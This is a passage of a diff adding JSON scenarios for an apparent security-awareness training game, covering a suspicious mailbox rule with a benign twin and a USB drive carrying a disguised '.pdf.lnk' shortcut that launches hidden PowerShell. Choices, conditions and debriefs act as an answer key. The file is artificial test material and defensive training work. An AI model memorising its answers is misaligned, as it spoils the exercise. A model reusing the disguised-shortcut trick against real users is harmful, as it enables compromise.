+                    "value": "*@vendor-primary.example.com to Statements"
+                  }
+                ],
+                "actions": [
+                  {
+                    "key": "keep",
+                    "value": "Keep the rule on"
+                  },
+                  {
+                    "key": "turnOff",
+                    "value": "Turn off the rule"
+                  },
+                  {
+                    "key": "delete",
+                    "value": "Delete rule myself"
+                  }
+                ]
+              },
+              {
+                "app": "browser",
+                "table": "bookmarks",
+                "id": "it-announcements",
+                "title": "IT announcements",
+                "status": "Company",
+                "fields": [
+                  {
+                    "key": "url",
+                    "value": "https://support.{{org.domain}}/news"
+                  }
+                ]
+              },
+              {
+                "app": "work",
+                "table": "notices",
+                "id": "rule-notice",
+                "title": "New inbox rule notice",
+                "status": "Unread",
+                "fields": [],
+                "actions": [
+                  {
+                    "key": "acknowledge",
+                    "value": "Acknowledge"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "Service Desk",
+                "number": "555-0100"
+              }
+            ],
+            "verify": [
+              {
+                "who": "it",
+                "says": "Not ours. Leave it off; we're resetting your sessions."
+              }
+            ],
+            "actions": [
+              {
+                "id": "keep",
+                "control": "work.action",
+                "arg": "rule-stmt.keep",
+                "choiceKey": "a",
+                "label": "Keep the rule on",
+                "lines": []
+              },
+              {
+                "id": "off",
+                "control": "work.action",
+                "arg": "rule-stmt.turnOff",
+                "choiceKey": "b",
+                "label": "Turn off the rule",
+                "lines": []
+              },
+              {
+                "id": "tell-desk",
+                "control": "chat.reply.send",
+                "arg": "thread:service-desk",
+                "choiceKey": "b",
+                "label": "Tell service desk",
+                "lines": []
+              },
+              {
+                "id": "delete",
+                "control": "work.action",
+                "arg": "rule-stmt.delete",
+                "choiceKey": "c",
+                "label": "Delete rule myself",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Keep the rule; IT probably set it up for you.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Turn it off and tell the service desk.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Delete the rule and carry on with the payments.",
+                "reaction": ""
+              }
+            ],
+            "condition": {
+              "after": "A4",
+              "choiceKeys": [
+                "a"
+              ]
+            }
+          },
+          {
+            "when": "11:40",
+            "host": "pc.files",
+            "medium": "PC_FILES",
+            "trigger": "Computer",
+            "notification": "{{org.name}} Endpoint Protection — 1 item from drive E: was quarantined",
+            "artifact": {
+              "from": "",
+              "replyTo": "",
+              "subject": "Drive E: (Salary review)",
+              "body": "The drive you plugged in earlier is still connected. A new file has appeared next to the salary sheet.",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "file.type",
+                "label": "Type",
+                "value": "Shortcut (.lnk), 2 KB"
+              },
+              {
+                "key": "file.target",
+                "label": "Target",
+                "value": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -w hidden …"
+              },
+              {
+                "key": "verify.1",
+                "label": "{{org.name}} protection history",
+                "value": "Quarantined: update.vbs from E:, 10:31. One process still active."
+              },
+              {
+                "key": "verify.2",
+                "label": "Service desk, 555-0100 (you dial)",
+                "value": "We see your PC calling out since 10:31. Leave it on; we're isolating it."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "file.type",
+                "find": "Shortcut",
+                "note": "Not a PDF: a shortcut that runs a program."
+              }
+            ],
+            "records": [],
+            "contacts": [
+              {
+                "name": "Service Desk",
+                "number": "555-0100"
+              }
+            ],
+            "files": [
+              {
+                "name": "Salary review.xlsx",
+                "size": "18 KB",
+                "folder": "E:/",
+                "kind": "file"
+              },
+              {
+                "name": "Salary review (safe copy).pdf.lnk",
+                "size": "2 KB",
+                "folder": "E:/",
+                "kind": "shortcut"
+              }
+            ],
+            "verify": [],
+            "actions": [
+              {
+                "id": "eject",
+                "control": "files.eject",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Eject drive",
+                "lines": []
+              },
+              {
+                "id": "report-file",
+                "control": "files.report",
+                "arg": "Salary review (safe copy).pdf.lnk",
+                "choiceKey": "a",
+                "label": "Report file",
+                "lines": []
+              },
+              {
+                "id": "open",
+                "control": "files.open",
+                "arg": "Salary review (safe copy).pdf.lnk",
+                "choiceKey": "b",
+                "label": "Open safe copy",
+                "lines": []
+              },
+              {
+                "id": "delete",
+                "control": "files.delete",
+                "arg": "Salary review (safe copy).pdf.lnk",
+                "choiceKey": "c",
+                "label": "Delete file",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Eject the drive and report the file.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Open the 'safe copy' to see the salary file.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Delete the new file and carry on.",
+                "reaction": ""
+              }
+            ],
+            "condition": {
+              "after": "D",
+              "choiceKeys": [
+                "a"
+              ]
+            }
+          }
+        ]
+      },
+      "otherwise": {
+        "id": "finance-admin-pc-alert-twin",
+        "isAttack": false,
+        "difficulty": "high",
+        "title": "The rule IT made",
+        "debrief": "Real: the rule was created by the Service Desk under CHG-1192, which the IT page announced. Habit: check where a change came from, then keep it, as you did.",
+        "setting": "{{now.weekday}}, 11:40. You are back at your desk before lunch.",
+        "message": "A notice pops up on your PC.",
+        "beats": [
+          {
+            "when": "11:40",
+            "host": "pc.mail",
+            "medium": "PC_EMAIL",
+            "trigger": "Computer",
+            "notification": "Mail — A new inbox rule was added to your mailbox",
+            "artifact": {
+              "from": "{{org.name}} Mail",
+              "replyTo": "",
+              "subject": "A new inbox rule was added to your mailbox",
+              "body": "A rule named \"Statements\" was added to your mailbox.\n\nIt moves messages from *@vendor-primary.example.com to Statements.\n\n[View rule]   [Keep rule]   [Turn off rule]",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "rule.created",
+                "label": "Rule details: created by",
+                "value": "Service Desk (CHG-1192), 08:30"
+              },
+              {
+                "key": "verify.1",
+                "label": "IT announcements (bookmark)",
+                "value": "CHG-1192: finance mailboxes get a 'Statements' rule for supplier statements ({{now.weekday}} 08:30)."
+              },
+              {
+                "key": "verify.2",
+                "label": "Service desk, 555-0100 (you dial)",
+                "value": "Yes, CHG-1192 is ours; we added that rule this morning."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "rule.created",
+                "find": "Service Desk",
+                "note": "Created under a change you can look up."
+              }
+            ],
+            "records": [
+              {
+                "app": "work",
+                "table": "mail_rules",
+                "id": "rule-stmt",
+                "title": "Statements",
+                "status": "On",
+                "fields": [
+                  {
+                    "key": "moves",
+                    "value": "*@vendor-primary.example.com to Statements"
+                  }
+                ],
+                "actions": [
+                  {
+                    "key": "keep",
+                    "value": "Keep the rule on"
+                  },
+                  {
+                    "key": "turnOff",
+                    "value": "Turn off the rule"
+                  },
+                  {
+                    "key": "delete",
+                    "value": "Delete rule myself"
+                  }
+                ]
+              },
+              {
+                "app": "browser",
+                "table": "bookmarks",
+                "id": "it-announcements",
+                "title": "IT announcements",
+                "status": "Company",
+                "fields": [
+                  {
+                    "key": "url",
+                    "value": "https://support.{{org.domain}}/news"
+                  }
+                ]
+              },
+              {
+                "app": "work",
+                "table": "notices",
+                "id": "rule-notice",
+                "title": "New inbox rule notice",
+                "status": "Unread",
+                "fields": [],
+                "actions": [
+                  {
+                    "key": "acknowledge",
+                    "value": "Acknowledge"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "Service Desk",
+                "number": "555-0100"
+              }
+            ],
+            "verify": [
+              {
+                "who": "it",
+                "says": "That's CHG-1192. Keep it."
+              }
+            ],
+            "actions": [
+              {
+                "id": "keep",
+                "control": "work.action",
+                "arg": "rule-stmt.keep",
+                "choiceKey": "a",
+                "label": "Keep the rule on",
+                "lines": []
+              },
+              {
+                "id": "ack",
+                "control": "work.action",
+                "arg": "rule-notice.acknowledge",
+                "choiceKey": "a",
+                "label": "Acknowledge",
+                "lines": []
+              },
+              {
+                "id": "off",
+                "control": "work.action",
+                "arg": "rule-stmt.turnOff",
+                "choiceKey": "b",
+                "label": "Turn off the rule",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Keep the rule and acknowledge the notice.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Turn off the rule, since you didn't ask for it.",
+                "reaction": ""
+              }
+            ]
+          }
+        ]
+      }
+    }
+  ]
+}
